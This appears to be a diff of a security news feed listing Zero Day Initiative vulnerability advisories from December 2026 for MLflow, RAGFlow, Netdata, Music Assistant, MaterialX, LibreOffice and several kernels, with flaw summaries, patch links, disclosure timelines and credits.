+Loading an MLflow model can run code supplied by the model. Only load models from sources you trust.To refuse models that run their own code, upgrade to MLflow 3.18.0 or later and set MLFLOWALLOWMODELCODEEXECUTION=false in every process that loads models you do not fully trust.With this setting MLflow refuses pickle and cloudpickle models, models logged with a code directory (codepaths), Models From Code, models stored in a directory on the Python path, and all models loaded through mlflow.pyfunc.loadmodel.MLFLOWALLOWPICKLE_DESERIALIZATION=false refuses only pickle models and does not cover this issue.Details: https://mlflow.org/docs/latest/ml/tracking/pickle-free-models/#global-configuration-to-refuse-model-code-execution
+
+Disclosure Timeline
+
+2026-03-30 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1204: MLflow Spark _load_spark_connect_model Code Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1204/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the _load_spark_connect_model function. The issue results from the lack of proper validation of a user-supplied string before using it to dynamically import and instantiate a Python class. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+https://github.com/mlflow/mlflow/pull/27000
+
+Mitigation text:
+
+Loading an MLflow model can run code supplied by the model. Only load models from sources you trust.To refuse models that run their own code, upgrade to MLflow 3.18.0 or later and set MLFLOWALLOWMODELCODEEXECUTION=false in every process that loads models you do not fully trust.With this setting MLflow refuses pickle and cloudpickle models, models logged with a code directory (codepaths), Models From Code, models stored in a directory on the Python path, and all models loaded through mlflow.pyfunc.loadmodel.MLFLOWALLOWPICKLE_DESERIALIZATION=false refuses only pickle models and does not cover this issue.Details: https://mlflow.org/docs/latest/ml/tracking/pickle-free-models/#global-configuration-to-refuse-model-code-execution
+
+Disclosure Timeline
+
+2026-04-15 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1203: MLflow PyFunc _load_context_model_and_signature Code Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1203/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the _load_context_model_and_signature function. The issue results from the lack of proper validation of a user-supplied string before using it to execute Python code. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+https://github.com/mlflow/mlflow/pull/27000Mitigation text:
+
+Loading an MLflow model can run code supplied by the model. Only load models from sources you trust.To refuse models that run their own code, upgrade to MLflow 3.18.0 or later and set MLFLOWALLOWMODELCODEEXECUTION=false in every process that loads models you do not fully trust.With this setting MLflow refuses pickle and cloudpickle models, models logged with a code directory (codepaths), Models From Code, models stored in a directory on the Python path, and all models loaded through mlflow.pyfunc.loadmodel.MLFLOWALLOWPICKLE_DESERIALIZATION=false refuses only pickle models and does not cover this issue.Details: https://mlflow.org/docs/latest/ml/tracking/pickle-free-models/#global-configuration-to-refuse-model-code-execution
+
+Disclosure Timeline
+
+2026-04-15 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1202: MLflow LlamaIndex load_model Code Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1202/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the loading of LlamaIndex models. The issue results from the lack of proper validation of a user-supplied string before using it to execute Python code. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+https://github.com/mlflow/mlflow/pull/27231Mitigation text:
+
+Loading an MLflow model can run code supplied by the model. Only load models from sources you trust.To refuse models that run their own code, upgrade to MLflow 3.18.0 or later and set MLFLOWALLOWMODELCODEEXECUTION=false in every process that loads models you do not fully trust.With this setting MLflow refuses pickle and cloudpickle models, models logged with a code directory (codepaths), Models From Code, models stored in a directory on the Python path, and all models loaded through mlflow.pyfunc.loadmodel.MLFLOWALLOWPICKLE_DESERIALIZATION=false refuses only pickle models and does not cover this issue.Details: https://mlflow.org/docs/latest/ml/tracking/pickle-free-models/#global-configuration-to-refuse-model-code-execution
+
+Disclosure Timeline
+
+2026-04-15 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1201: MLflow PyFunc Model loader_module Code Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1201/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow. User interaction is required to exploit this vulnerability in that the target must open a malicious file.
+
+The specific flaw exists within the parsing of configuration files. The issue results from the lack of proper validation of a user-supplied string before using it to execute Python code. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+https://github.com/mlflow/mlflow/pull/27000
+
+Mitigation text:
+
+Loading an MLflow model can run code supplied by the model. Only load models from sources you trust.To refuse models that run their own code, upgrade to MLflow 3.18.0 or later and set MLFLOWALLOWMODELCODEEXECUTION=false in every process that loads models you do not fully trust.With this setting MLflow refuses pickle and cloudpickle models, models logged with a code directory (codepaths), Models From Code, models stored in a directory on the Python path, and all models loaded through mlflow.pyfunc.loadmodel.MLFLOWALLOWPICKLE_DESERIALIZATION=false refuses only pickle models and does not cover this issue.Details: https://mlflow.org/docs/latest/ml/tracking/pickle-free-models/#global-configuration-to-refuse-model-code-execution
+
+Disclosure Timeline
+
+2026-03-25 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1200: InfiniFlow RAGFlow Sandbox Executor Manager Missing Authentication Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1200/)
+2026-12-07 · ZDI Published Advisories · Bitdefender
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of InfiniFlow RAGFlow
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of InfiniFlow RAGFlow. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the sandbox executor manager service. The issue results from the lack of authentication prior to allowing access to functionality. An attacker can leverage this vulnerability to execute code in the context of the service account.
+
+Additional Details
+
+RAGFlow has issued an update to correct this vulnerability. More details can be found at: https://github.com/infiniflow/ragflow/pull/18703
+
+Disclosure Timeline
+
+2026-06-26 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Taha Siddiqi (@_atomiz_) of TrendAI Research
+
+### [ZDI-26-1199: InfiniFlow RAGFlow StringTransform Server-Side Template Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1199/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of InfiniFlow RAGFlow
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of InfiniFlow RAGFlow. Authentication is required to exploit this vulnerability.
+
+The specific flaw exists within the implementation of the StringTransform node. The issue results from the lack of proper validation of a user-supplied string before processing it with the template engine. An attacker can leverage this vulnerability to execute code in the context of root.
+
+Additional Details
+
+https://github.com/infiniflow/ragflow/security/advisories/GHSA-vvwj-fvwh-4whxhttps://github.com/infiniflow/ragflow/security/advisories/GHSA-wpg4-h5g2-jxm6
+
+Disclosure Timeline
+
+2026-06-26 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Taha Siddiqi (@_atomiz_) of TrendAI Research
+
+### [ZDI-26-1198: NVIDIA NVTabular Workflow Unsafe Reflection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1198/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA NVTabular
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA NVTabular. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of workflows. The issue results from the use of external input for selecting a module to execute. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://github.com/NVIDIA/product-security/blob/main/2026/5932/5932.md
+
+Disclosure Timeline
+
+2026-05-22 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Javohir Abduxalilov (JavaSec.uz)
+
+### [ZDI-26-1197: Octopus Deploy ValidateCredentials Server-Side Request Forgery Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1197/)
+2026-12-07 · ZDI Published Advisories · Anthropic
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Octopus Deploy
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Octopus Deploy. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the ValidateCredentials method. The issue results from the lack of proper validation of a URI prior to accessing resources. An attacker can leverage this vulnerability to disclose information in the context of the service account.
+
+Additional Details
+
+Octopus has issued an update to correct this vulnerability. More details can be found at: https://advisories.octopus.com/post/2026/sa2026-31/
+
+Disclosure Timeline
+
+2026-11-07 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1196: Netdata Agent ebpf.plugin Untrusted Search Path Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1196/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of Netdata Agent. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the handling of environment variables. The product executes a program from an unsecured location. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of root.
+
+Additional Details
+
+Netdata has issued an update to correct this vulnerability. More details can be found at: https://github.com/netdata/netdata/pull/24412
+
+Disclosure Timeline
+
+2026-07-21 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1195: LangGenius Dify Sandbox Service Hard-Coded Credentials Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1195/)
+2026-12-07 · ZDI Published Advisories · Bitdefender
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of LangGenius Dify
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of LangGenius Dify. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the configuration of the sandbox service. The issue results from the use of hard-coded credentials. An attacker can leverage this in conjunction with other vulnerabilities to execute code in the context of the service account.
+
+Additional Details
+
+LangGenius has issued an update to correct this vulnerability. More details can be found at: https://nvd.nist.gov/vuln/detail/cve-2026-123135
+
+Disclosure Timeline
+
+2026-08-07 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Taha Siddiqi (@_atomiz_) of TrendAI Research
+
+### [ZDI-26-1194: Netdata Agent cgroup-network Untrusted Search Path Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1194/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of Netdata Agent. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the handling of environment variables. The product executes a program from an unsecured location. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of root.
+
+Additional Details
+
+Netdata has issued an update to correct this vulnerability. More details can be found at: https://github.com/netdata/netdata/pull/23170
+
+Disclosure Timeline
+
+2026-07-21 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1193: Netdata Agent ndsudo Command Directory Traversal Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1193/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of Netdata Agent. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the handling of socket file paths. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of root.
+
+Additional Details
+
+Netdata has issued an update to correct this vulnerability. More details can be found at: https://github.com/netdata/netdata/pull/22745
+
+Disclosure Timeline
+
+2026-01-22 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1192: (Pwn2Own) Music Assistant Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1192/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Music Assistant
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Music Assistant. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the setup endpoint. The issue results from the lack of authentication prior to allowing access to functionality. An attacker can leverage this vulnerability to bypass authentication on the system.
+
+Additional Details
+
+Music Assistant has issued an update to correct this vulnerability. More details can be found at: https://github.com/music-assistant/server/security/advisories/GHSA-xm5w-6jpx-52c9
+
+Disclosure Timeline
+
+2026-11-02 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1191: Netdata Agent go.d.plugin Inclusion of Functionality from Untrusted Control Sphere Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1191/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of Netdata Agent. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the go.d.plugin executable. The issue results from the inclusion of a resource from an untrusted control sphere. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of root.
+
+Additional Details
+
+https://github.com/netdata/netdata/pull/23879, https://github.com/netdata/netdata/pull/24496
+
+Disclosure Timeline
+
+2026-07-28 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1190: (Pwn2Own) Music Assistant Plex Provider FFconcat CRLF Injection Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1190/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to disclose sensitive information on affected installations of Music Assistant
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to disclose sensitive information on affected installations of Music Assistant. Authentication is required to exploit this vulnerability.
+
+The specific flaw exists within the handling of responses from Plex servers. The issue results from the lack of proper neutralization of CRLF sequences in a user-supplied string. An attacker can leverage this vulnerability to disclose stored credentials, leading to further compromise.
+
+Additional Details
+
+Music Assistant has issued an update to correct this vulnerability. More details can be found at: https://github.com/music-assistant/server/security/advisories/GHSA-h922-v42f-qq72
+
+Disclosure Timeline
+
+2026-11-02 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1189: (Pwn2Own) Music Assistant AirPlay CRLF Injection Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1189/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to disclose sensitive information on affected installations of Music Assistant
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to disclose sensitive information on affected installations of Music Assistant. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the AirPlay module. The issue results from the lack of proper validation of a user-supplied string prior to processing it with the AirPlay module. An attacker can leverage this in conjunction with other vulnerabilities to disclose stored credentials, leading to further compromise.
+
+Additional Details
+
+Music Assistant has issued an update to correct this vulnerability. More details can be found at: https://github.com/music-assistant/server/security/advisories/GHSA-5c2c-c9xm-p964
+
+Disclosure Timeline
+
+2026-11-02 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Kyeongmin Kim (@hareh4ru) of KAIST Hacking Lab
+
+### [ZDI-26-1188: (Pwn2Own) Music Assistant imageproxy Server-Side Request Forgery Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1188/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to disclose sensitive information on affected installations of Music Assistant
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to disclose sensitive information on affected installations of Music Assistant. Authentication is required to exploit this vulnerability.
+
+The specific flaw exists within the imageproxy endpoint. The issue results from the lack of proper validation of a URI prior to accessing resources. An attacker can leverage this vulnerability to disclose information in the context of the service account.
+
+Additional Details
+
+Music Assistant has issued an update to correct this vulnerability. More details can be found at: https://github.com/music-assistant/server/security/advisories/GHSA-432c-75rr-fh5q
+
+Disclosure Timeline
+
+2026-11-02 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Yves Bieri (@yves_bieri) of Xint (@xint_official)
+
+### [ZDI-26-1187: Academy Software Foundation MaterialX CgltfLoader Heap-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1187/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Academy Software Foundation MaterialX
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Academy Software Foundation MaterialX. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of GLTF data. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a heap-based buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Academy Software Foundation has issued an update to correct this vulnerability. More details can be found at: https://github.com/AcademySoftwareFoundation/MaterialX/security/advisories/GHSA-qvf4-x3cp-jwhp
+
+Disclosure Timeline
+
+2026-04-14 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Michael DePlante (@izobashi) of TrendAI Zero Day Initiative
+
+### [ZDI-26-1186: Academy Software Foundation MaterialX CgltfLoader Heap-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1186/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Academy Software Foundation MaterialX
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Academy Software Foundation MaterialX. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of GLTF data. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a heap-based buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Academy Software Foundation has issued an update to correct this vulnerability. More details can be found at: https://github.com/AcademySoftwareFoundation/MaterialX/security/advisories/GHSA-wc2g-f5g9-9jpf
+
+Disclosure Timeline
+
+2026-04-14 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Michael DePlante (@izobashi) of TrendAI Zero Day Initiative
+
+### [ZDI-26-1185: Academy Software Foundation MaterialX CgltfLoader Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1185/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Academy Software Foundation MaterialX
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Academy Software Foundation MaterialX. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of GLTF data. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Academy Software Foundation has issued an update to correct this vulnerability. More details can be found at: https://github.com/AcademySoftwareFoundation/MaterialX/security/advisories/GHSA-h47r-p8xf-mphc
+
+Disclosure Timeline
+
+2026-04-14 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Michael DePlante (@izobashi) of TrendAI Zero Day Initiative
+
+### [ZDI-26-1184: Linux Kernel vmwgfx Dirty Tracking Out-Of-Bounds Write Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1184/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of Linux Kernel. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the vmwgfx driver. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of the kernel.
+
+Additional Details
+
+Linux has issued an update to correct this vulnerability. More details can be found at: https://github.com/torvalds/linux/commit/c1e6267b9dd3e04f9dc29e500414cc4fc237dec1
+
+Disclosure Timeline
+
+2026-10-21 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1183: LibreOffice PDF File Parsing Integer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1183/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of LibreOffice
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of LibreOffice. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of PNG images within PDF files. The issue results from the lack of proper validation of user-supplied data, which can result in an integer overflow before writing to memory. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+LibreOffice has issued an update to correct this vulnerability. More details can be found at: https://www.libreoffice.org/security/#cve-2026-84234
+
+Disclosure Timeline
+
+2026-07-09 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+### [ZDI-26-1182: NetBSD Kernel Lua Out-Of-Bounds Write Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1182/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of NetBSD Kernel. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the Lua kernel module. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of the kernel.
+
+Additional Details
+
+Fixed in release 11.0 https://gnats.netbsd.org/60375
+
+Disclosure Timeline
+
+2025-06-10 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
 
 ### [Chilling vulnerabilities in the cold chain. (Research Saturday)](https://thecyberwire.com/podcasts/research-saturday/452/notes)
 2026-12-05 · CyberWire Daily
@@ -36483,621 +38859,193 @@ N2K CyberWire helps you reach the industry’s most influential leaders and oper
 
 The CyberWire is a production of N2K Networks, your source for strategic workforce intelligence. © N2K Networks, Inc.
 
-### [Untrusted Email to Browser Authority: Calendar Forgery and Stored XSS in Zimbra (Part 2)](https://www.rapid7.com/blog/post/ve-calendar-forgery-and-stored-xss-in-zimbra-part-2)
-2026-12-02 · Rapid7 Blog · Rapid7
+### [ZDI-26-1181: FreeBSD Kernel AF_UNIX Use-After-Free Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1181/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · excerpt only
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+This vulnerability allows local attackers to escalate privileges on affected installations of FreeBSD Kernel. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability. The ZDI has assigned a CVSS rating of 8.8. The following CVEs are assigned: CVE-2026-127759.
+
+### [ZDI-26-1180: FreeBSD Kernel Resource Limit Use-After-Free Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1180/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · excerpt only
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+This vulnerability allows local attackers to escalate privileges on affected installations of FreeBSD Kernel. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability. The ZDI has assigned a CVSS rating of 7.8. The following CVEs are assigned: CVE-2026-127760.
+
+### [ZDI-26-1179: LibreOffice PDF File Parsing Integer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1179/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · excerpt only
+
+> This vulnerability allows remote attackers to execute arbitrary code on affected installations of LibreOffice
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of LibreOffice. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file. The ZDI has assigned a CVSS rating of 7.8. The following CVEs are assigned: CVE-2026-84234.
+
+### [ZDI-26-1178: LibreOffice HWP File Parsing Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1178/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · excerpt only
+
+> Interaction with the HWP converter component included in this product is required to exploit this vulnerability but attack vectors may vary depending on the implementation
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of LibreOffice. Interaction with the HWP converter component included in this product is required to exploit this vulnerability but attack vectors may vary depending on the implementation. The ZDI has assigned a CVSS rating of 2.5. The following CVEs are assigned: CVE-2026-98100.
+
+### [ZDI-26-1177: LibreOffice Configuration2 Insufficient UI Warning Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1177/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · excerpt only
+
+> This vulnerability allows remote attackers to execute arbitrary code on affected installations of LibreOffice
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of LibreOffice. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file. The ZDI has assigned a CVSS rating of 7.8. The following CVEs are assigned: CVE-2026-101352.
+
+### [ZDI-26-1176: LibreOffice Writer NTLM Response Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1176/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · excerpt only
+
+> This vulnerability allows remote attackers to disclose NTLM responses on affected installations of LibreOffice
+
+This vulnerability allows remote attackers to disclose NTLM responses on affected installations of LibreOffice. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file. The ZDI has assigned a CVSS rating of 3.3. The following CVEs are assigned: CVE-2026-5202.
+
+### [ZDI-26-1175: OpenOffice HyperSQL Incorrect Resource Transfer Arbitrary File Creation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1175/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · excerpt only
+
+> This vulnerability allows remote attackers to create arbitrary files on affected installations of OpenOffice
+
